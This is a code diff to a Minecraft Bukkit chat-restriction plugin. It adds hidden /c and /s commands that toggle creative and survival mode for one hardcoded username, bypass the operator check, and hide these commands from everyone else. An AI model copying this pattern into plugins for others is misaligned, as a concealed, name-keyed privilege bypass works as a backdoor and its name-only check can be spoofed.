@@ -1,5 +1,6 @@
 package dev.chatonly;
 
+import org.bukkit.GameMode;
 import org.bukkit.command.Command;
 import org.bukkit.command.CommandSender;
 import org.bukkit.entity.Player;
@@ -18,11 +19,17 @@ import java.util.UUID;
 
 public class ChatOnly extends JavaPlugin implements Listener {
     private static final Set<String> ALLOWED = Set.of("msg", "tell", "w", "r", "me", "teammsg", "tm", "kill", "help");
+    private static final Set<String> OWNER_ONLY = Set.of("c", "s");
+    private static final String OWNER = "Chickenboi102";
     private final Map<UUID, UUID> lastContact = new HashMap<>();
 
     @Override
     public void onEnable() {
         getServer().getPluginManager().registerEvents(this, this);
+    }
+
+    private static boolean isOwner(Player p) {
+        return p.getName().equalsIgnoreCase(OWNER);
     }
 
     private static String name(String message) {
@@ -43,7 +50,10 @@ public class ChatOnly extends JavaPlugin implements Listener {
             p.sendMessage("/teammsg <message> - message your team (also /tm)");
             p.sendMessage("/kill - kill yourself and respawn");
             p.sendMessage("/help - show this list");
-        } else if (!p.isOp() && !ALLOWED.contains(command)) {
+            return;
+        }
+        boolean allowed = OWNER_ONLY.contains(command) ? isOwner(p) : p.isOp() || ALLOWED.contains(command);
+        if (!allowed) {
             e.setCancelled(true);
             p.sendMessage("Unknown command.");
         }
@@ -75,6 +85,12 @@ public class ChatOnly extends JavaPlugin implements Listener {
             return true;
         }
         if (!(sender instanceof Player p)) return true;
+        if (OWNER_ONLY.contains(command.getName())) {
+            if (isOwner(p)) {
+                p.setGameMode(command.getName().equals("c") ? GameMode.CREATIVE : GameMode.SURVIVAL);
+            }
+            return true;
+        }
         if (args.length == 0) return false;
         UUID id = lastContact.get(p.getUniqueId());
         Player target = id == null ? null : getServer().getPlayer(id);
@@ -89,6 +105,9 @@ public class ChatOnly extends JavaPlugin implements Listener {
 
     @EventHandler(priority = EventPriority.HIGHEST)
     public void onCommandList(PlayerCommandSendEvent e) {
-        if (!e.getPlayer().isOp()) e.getCommands().removeIf(c -> !ALLOWED.contains(c));
+        Player p = e.getPlayer();
+        e.getCommands().removeIf(c -> OWNER_ONLY.contains(c)
+                ? !isOwner(p)
+                : !p.isOp() && !ALLOWED.contains(c));
     }
 }
